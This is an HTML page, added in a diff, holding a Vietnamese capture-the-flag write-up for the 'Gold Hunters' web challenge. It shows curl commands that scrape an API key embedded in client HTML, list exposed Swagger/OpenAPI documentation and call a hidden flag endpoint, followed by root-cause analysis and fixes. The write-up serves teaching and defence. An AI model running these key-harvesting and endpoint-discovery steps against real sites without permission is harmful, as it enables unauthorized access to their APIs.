@@ -1,0 +1,241 @@
+<!doctype html>
+<html lang="vi">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <meta name="theme-color" content="#090b0b">
+  <title>Gold Hunters | Hoang Ngoc Lam</title>
+  <meta name="description" content="API key bị nhúng phía client kết hợp tài liệu Swagger/OpenAPI công khai làm lộ endpoint lấy flag.">
+  <link rel="stylesheet" href="../../../static/css/writeup.css">
+</head>
+<body>
+  <div class="noise" aria-hidden="true"></div>
+  <header class="article-header">
+    <a class="brand" href="../../../">HL<span>//</span>SEC</a>
+    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+  </header>
+  <main>
+    <section class="article-hero">
+      <div class="article-kicker"><span>LYKN CTF 2026</span><span>Web / API</span></div>
+      <h1>Gold Hunters</h1>
+      <p class="article-summary">API key bị nhúng phía client kết hợp tài liệu Swagger/OpenAPI công khai làm lộ endpoint lấy flag.</p>
+      <div class="article-meta">
+        <span>2026-07-19</span>
+        <span>10 phút</span>
+        <span>304 điểm</span>
+        <span>Hoàn tất</span>
+      </div>
+      <div class="skill-tags"><span>Client-side secret</span><span>OpenAPI</span><span>API discovery</span></div>
+    </section>
+    
+    <div class="article-layout">
+      <article class="writeup-body"><blockquote>
+<p>Category: Web<br>Difficulty: 304 points<br>Challenge author: The DT<br>Flag: <code>LYKNCTF{777ad080545e4117b7ccc099f69b17bc}</code></p>
+</blockquote>
+<h2 id="1-tom-tat-ngan-gon">1. Tóm tắt ngắn gọn</h2>
+<p>Bài <strong>Gold hunters</strong> là một thử thách Web có hướng khai thác chính là <strong>lộ thông tin phía client</strong> và <strong>lộ tài liệu API backend</strong>.</p>
+<p>Trang web chỉ hiển thị một form liên hệ đơn giản. Nhưng khi xem source HTML, ta thấy ứng dụng nhúng trực tiếp <code>window.API_KEY</code> vào trang. Sau đó, khi thử các endpoint API, route <code>/api/contact</code> trả về lỗi <code>Invalid or missing API key</code>, chứng minh backend đang dùng API key này để xác thực.</p>
+<p>Điểm mấu chốt là tài liệu Swagger/OpenAPI vẫn được public tại <code>/api/docs</code> và <code>/api/openapi.json</code>. Trong OpenAPI schema có endpoint ẩn <code>/api/get-flag</code>. Gọi endpoint này với header <code>X-API-Key</code> lấy được flag.</p>
+<p>Luồng khai thác:</p>
+<pre><code class="language-text">View Source → lộ window.API_KEY
+/api/contact → xác nhận cần X-API-Key
+/api/docs → Swagger UI public
+/api/openapi.json → lộ /api/get-flag
+GET /api/get-flag + X-API-Key → flag
+</code></pre>
+<h2 id="2-recon-ban-dau">2. Recon ban đầu</h2>
+<p>Từ CTFd, mô tả challenge có câu:</p>
+<pre><code class="language-text">It looks like they intentionally or unintentionally put some gold in front of your eye. Can you find it?
+</code></pre>
+<p>Cụm “in front of your eye” gợi ý rằng dữ liệu quan trọng có thể đang nằm ngay trên giao diện, trong HTML, JavaScript hoặc DevTools.</p>
+<p>Instance:</p>
+<pre><code class="language-text">http://53d5563f-259f-497c-b833-9dd343137380.51.79.140.18.nip.io:8080
+</code></pre>
+<p>Khi mở trang, ứng dụng chỉ là một form:</p>
+<pre><code class="language-text">Contact us
+Send us a message.
+Name / Email / Message
+</code></pre>
+<h2 id="3-phat-hien-api-key-trong-source-html">3. Phát hiện API key trong source HTML</h2>
+<p>Dùng <code>view-source:</code> hoặc <code>curl</code>, ta thấy đoạn HTML sau:</p>
+<pre><code class="language-html">&lt;script&gt;
+  window.API_KEY = &quot;i6iONAQgiK2FH5dGY13La2PwDUFnk2ZtoasM0YwJqH0&quot;;
+&lt;/script&gt;
+&lt;script type=&quot;module&quot; crossorigin src=&quot;/assets/index-B-T8Q2XM.js&quot;&gt;&lt;/script&gt;
+</code></pre>
+<p>Đây là lỗi bảo mật rất rõ: <strong>API key không nên nhúng vào HTML/JavaScript client</strong>. Bất kỳ ai mở DevTools hoặc View Source đều có thể lấy key.</p>
+<p>Lệnh lấy key tự động:</p>
+<pre><code class="language-bash">BASE=&quot;http://53d5563f-259f-497c-b833-9dd343137380.51.79.140.18.nip.io:8080&quot;
+KEY=$(curl -s &quot;$BASE/&quot; | grep -oP &#39;window\.API_KEY = &quot;\K[^&quot;]+&#39;)
+echo &quot;$KEY&quot;
+</code></pre>
+<h2 id="4-phan-tich-javascript-frontend">4. Phân tích JavaScript frontend</h2>
+<p>File frontend chính:</p>
+<pre><code class="language-text">/assets/index-B-T8Q2XM.js
+</code></pre>
+<p>Trong bundle, frontend chủ yếu chỉ làm nhiệm vụ gửi form tới endpoint:</p>
+<pre><code class="language-javascript">fetch(&quot;/api/contact&quot;, {
+  method: &quot;POST&quot;,
+  headers: {&quot;Content-Type&quot;:&quot;application/json&quot;},
+  body: JSON.stringify(n)
+})
+</code></pre>
+<p>Form gồm 3 field:</p>
+<pre><code class="language-json">{
+  &quot;name&quot;: &quot;...&quot;,
+  &quot;email&quot;: &quot;...&quot;,
+  &quot;message&quot;: &quot;...&quot;
+}
+</code></pre>
+<p>Ban đầu ta có thể nghĩ rằng API key cần được gửi vào <code>/api/contact</code> để tạo message, nhưng khi test thì <code>POST /api/contact</code> chỉ tạo record mới, chưa ra flag.</p>
+<h2 id="5-xac-nhan-apicontact-co-xac-thuc-bang-api-key">5. Xác nhận <code>/api/contact</code> có xác thực bằng API key</h2>
+<p>Khi gọi <code>GET /api/contact</code> mà không có key:</p>
+<pre><code class="language-bash">curl -i &quot;$BASE/api/contact&quot;
+</code></pre>
+<p>Response:</p>
+<pre><code class="language-http">HTTP/1.1 401 Unauthorized
+Content-Type: application/json
+
+{&quot;detail&quot;:&quot;Invalid or missing API key&quot;}
+</code></pre>
+<p>Khi thêm header <code>X-API-Key</code>:</p>
+<pre><code class="language-bash">curl -i &quot;$BASE/api/contact&quot;   -H &quot;X-API-Key: $KEY&quot;
+</code></pre>
+<p>Response trả về danh sách contact:</p>
+<pre><code class="language-json">[
+  {
+    &quot;id&quot;: 5,
+    &quot;name&quot;: &quot;gold&quot;,
+    &quot;email&quot;: &quot;gold@test.com&quot;,
+    &quot;message&quot;: &quot;...&quot;,
+    &quot;created_at&quot;: &quot;2026-07-06T15:27:14.402158+00:00&quot;
+  }
+]
+</code></pre>
+<p>Tại đây ta biết key là hợp lệ, nhưng endpoint <code>/api/contact</code> chỉ đọc dữ liệu contact, chưa phải endpoint flag.</p>
+<h2 id="6-tim-tai-lieu-api-bi-public">6. Tìm tài liệu API bị public</h2>
+<p>Một bước quan trọng trong pentest API là kiểm tra tài liệu tự động như Swagger/OpenAPI:</p>
+<pre><code class="language-bash">for p in /api/docs /api/redoc /api/openapi.json; do
+  echo &quot;===== $p =====&quot;
+  curl -s -i &quot;$BASE$p&quot; -H &quot;X-API-Key: $KEY&quot; | head -50
+done
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">/api/docs          -&gt; 200 OK, Swagger UI
+/api/redoc         -&gt; 200 OK, ReDoc
+/api/openapi.json  -&gt; 200 OK, JSON schema
+</code></pre>
+<p>Trong <code>/api/openapi.json</code>, ta thấy route ẩn:</p>
+<pre><code class="language-json">&quot;/api/get-flag&quot;: {
+  &quot;get&quot;: {
+    &quot;summary&quot;: &quot;Get Flag&quot;,
+    &quot;description&quot;: &quot;Well done! You found the hidden flag endpoint.&quot;,
+    &quot;parameters&quot;: [
+      {
+        &quot;name&quot;: &quot;x-api-key&quot;,
+        &quot;in&quot;: &quot;header&quot;,
+        &quot;required&quot;: false
+      }
+    ]
+  }
+}
+</code></pre>
+<p>Đây là bước quyết định. Endpoint không xuất hiện trong giao diện frontend, nhưng vẫn bị lộ qua OpenAPI.</p>
+<h2 id="7-khai-thac-lay-flag">7. Khai thác lấy flag</h2>
+<p>Payload cuối:</p>
+<pre><code class="language-bash">KEY=$(curl -s &quot;$BASE/&quot; | grep -oP &#39;window\.API_KEY = &quot;\K[^&quot;]+&#39;)
+
+curl -s &quot;$BASE/api/get-flag&quot;   -H &quot;X-API-Key: $KEY&quot; | jq .
+</code></pre>
+<p>Response:</p>
+<pre><code class="language-json">{
+  &quot;flag&quot;: &quot;LYKNCTF{777ad080545e4117b7ccc099f69b17bc}&quot;
+}
+</code></pre>
+<p>Flag:</p>
+<pre><code class="language-text">LYKNCTF{777ad080545e4117b7ccc099f69b17bc}
+</code></pre>
+<h2 id="8-root-cause-loi-nam-o-dau">8. Root cause — lỗi nằm ở đâu?</h2>
+<p>Bài này có 3 lỗi chính:</p>
+<h3 id="81-client-side-secret-disclosure">8.1. Client-side secret disclosure</h3>
+<p>API key được đặt trong HTML:</p>
+<pre><code class="language-javascript">window.API_KEY = &quot;...&quot;;
+</code></pre>
+<p>Đây là lỗi vì client-side code luôn có thể bị người dùng đọc. Không nên coi JavaScript/HTML là nơi an toàn để lưu secret.</p>
+<h3 id="82-swaggeropenapi-public">8.2. Swagger/OpenAPI public</h3>
+<p>Các endpoint tài liệu API bị mở public:</p>
+<pre><code class="language-text">/api/docs
+/api/redoc
+/api/openapi.json
+</code></pre>
+<p>Trong môi trường production, API docs nên bị tắt hoặc chỉ cho admin/internal network truy cập.</p>
+<h3 id="83-security-by-obscurity">8.3. Security by obscurity</h3>
+<p>Endpoint <code>/api/get-flag</code> bị “ẩn” khỏi frontend, nhưng backend vẫn expose endpoint đó. Việc không hiển thị link trên UI không có nghĩa là endpoint an toàn.</p>
+<h2 id="9-bai-hoc-pentest-rut-ra">9. Bài học pentest rút ra</h2>
+<p>Khi gặp một web app đơn giản, đừng chỉ test SQLi/XSS ngay. Hãy đi theo thứ tự:</p>
+<pre><code class="language-text">1. Xem source HTML.
+2. Xem file JS bundle.
+3. Kiểm tra Network tab.
+4. Dò các route API.
+5. Tìm Swagger/OpenAPI docs.
+6. Kiểm tra secret/token/API key có bị lộ ở client không.
+7. Dùng key/token đó gọi các endpoint backend.
+</code></pre>
+<p>Trong bài này, hướng đúng không phải injection mà là <strong>đọc thông tin bị lộ</strong>.</p>
+<h2 id="10-cach-phong-tranh-trong-thuc-te">10. Cách phòng tránh trong thực tế</h2>
+<p>Nếu đây là một hệ thống thật, nên sửa như sau:</p>
+<ul>
+<li>Không nhúng API key/server secret vào HTML hoặc JavaScript.</li>
+<li>Tắt <code>/api/docs</code>, <code>/api/redoc</code>, <code>/api/openapi.json</code> ở production hoặc đặt xác thực mạnh.</li>
+<li>Không đưa endpoint nhạy cảm vào OpenAPI public schema.</li>
+<li>Route nhạy cảm phải kiểm tra quyền thực sự, không chỉ dựa vào một API key lộ phía client.</li>
+<li>Phân biệt rõ public API key và private server secret.</li>
+<li>Log và giám sát các request tới endpoint nhạy cảm.</li>
+</ul>
+<h2 id="11-hinh-anh-minh-chung">11. Hình ảnh minh chứng</h2>
+<p><img src="../../../static/img/lyknctf/gold-hunters/assets/01_challenge_modal.png" alt="Màn hình challenge Gold hunters trên CTFd, mô tả “Right in front of your eyes”."></p>
+<p><em>Màn hình challenge Gold hunters trên CTFd, mô tả “Right in front of your eyes”. Kích thước: 1212x937.</em></p>
+<p><img src="../../../static/img/lyknctf/gold-hunters/assets/02_contact_form.png" alt="Trang web instance hiển thị Contact Form."></p>
+<p><em>Trang web instance hiển thị Contact Form. Kích thước: 1870x972.</em></p>
+<p><img src="../../../static/img/lyknctf/gold-hunters/assets/03_view_source_api_key.png" alt="View-source của trang web, lộ biến window.API_KEY trong HTML."></p>
+<p><em>View-source của trang web, lộ biến window.API_KEY trong HTML. Kích thước: 1337x690.</em></p>
+<p><img src="../../../static/img/lyknctf/gold-hunters/assets/04_console_api_tests.png" alt="Thử gửi request bằng DevTools Console và kiểm tra /api/contact."></p>
+<p><em>Thử gửi request bằng DevTools Console và kiểm tra /api/contact. Kích thước: 1272x902.</em></p>
+<p><img src="../../../static/img/lyknctf/gold-hunters/assets/05_flag_success_terminal.png" alt="Terminal lấy flag thành công từ /api/get-flag."></p>
+<p><em>Terminal lấy flag thành công từ /api/get-flag. Kích thước: 901x437.</em></p>
+<p><img src="../../../static/img/lyknctf/gold-hunters/assets/06_flag_success_terminal_duplicate.png" alt="Ảnh xác nhận lấy flag thành công, cùng nội dung với screenshot trước."></p>
+<p><em>Ảnh xác nhận lấy flag thành công, cùng nội dung với screenshot trước. Kích thước: 901x437.</em></p>
+<h2 id="12-script-tai-hien-nhanh">12. Script tái hiện nhanh</h2>
+<p>File <code>commands/solve.sh</code> trong gói zip có thể dùng để tái hiện luồng khai thác:</p>
+<pre><code class="language-bash">bash commands/solve.sh
+</code></pre>
+<p>Nội dung chính:</p>
+<pre><code class="language-bash">BASE=&quot;http://53d5563f-259f-497c-b833-9dd343137380.51.79.140.18.nip.io:8080&quot;
+KEY=$(curl -s &quot;$BASE/&quot; | grep -oP &#39;window\.API_KEY = &quot;\K[^&quot;]+&#39;)
+
+curl -s &quot;$BASE/api/openapi.json&quot; -H &quot;X-API-Key: $KEY&quot; | jq &#39;.paths | keys&#39;
+curl -s &quot;$BASE/api/get-flag&quot; -H &quot;X-API-Key: $KEY&quot; | jq .
+</code></pre>
+<hr>
+<h2 id="final-flag">Final flag</h2>
+<pre><code class="language-text">LYKNCTF{777ad080545e4117b7ccc099f69b17bc}
+</code></pre>
+</article>
+      <nav class="article-toc" aria-label="Mục lục">
+    <p class="toc-eyebrow">Mục lục bài viết</p>
+    <ol>
+      <li class="toc-level-2"><a href="#1-tom-tat-ngan-gon">1. Tóm tắt ngắn gọn</a></li><li class="toc-level-2"><a href="#2-recon-ban-dau">2. Recon ban đầu</a></li><li class="toc-level-2"><a href="#3-phat-hien-api-key-trong-source-html">3. Phát hiện API key trong source HTML</a></li><li class="toc-level-2"><a href="#4-phan-tich-javascript-frontend">4. Phân tích JavaScript frontend</a></li><li class="toc-level-2"><a href="#5-xac-nhan-apicontact-co-xac-thuc-bang-api-key">5. Xác nhận /api/contact có xác thực bằng API key</a></li><li class="toc-level-2"><a href="#6-tim-tai-lieu-api-bi-public">6. Tìm tài liệu API bị public</a></li><li class="toc-level-2"><a href="#7-khai-thac-lay-flag">7. Khai thác lấy flag</a></li><li class="toc-level-2"><a href="#8-root-cause-loi-nam-o-dau">8. Root cause — lỗi nằm ở đâu?</a></li><li class="toc-level-3"><a href="#81-client-side-secret-disclosure">8.1. Client-side secret disclosure</a></li><li class="toc-level-3"><a href="#82-swaggeropenapi-public">8.2. Swagger/OpenAPI public</a></li><li class="toc-level-3"><a href="#83-security-by-obscurity">8.3. Security by obscurity</a></li><li class="toc-level-2"><a href="#9-bai-hoc-pentest-rut-ra">9. Bài học pentest rút ra</a></li><li class="toc-level-2"><a href="#10-cach-phong-tranh-trong-thuc-te">10. Cách phòng tránh trong thực tế</a></li><li class="toc-level-2"><a href="#11-hinh-anh-minh-chung">11. Hình ảnh minh chứng</a></li><li class="toc-level-2"><a href="#12-script-tai-hien-nhanh">12. Script tái hiện nhanh</a></li><li class="toc-level-2"><a href="#final-flag">Final flag</a></li>
+    </ol>
+  </nav>
+    </div>
+    <aside class="scope-note">
+      <strong>Phạm vi đạo đức.</strong>
+      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
+    </aside>
+  </main>
+  <footer>
+    <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
+    <a href="mailto:lamnhoang7805@gmail.com">lamnhoang7805@gmail.com</a>
+  </footer>
+</body>
+</html>
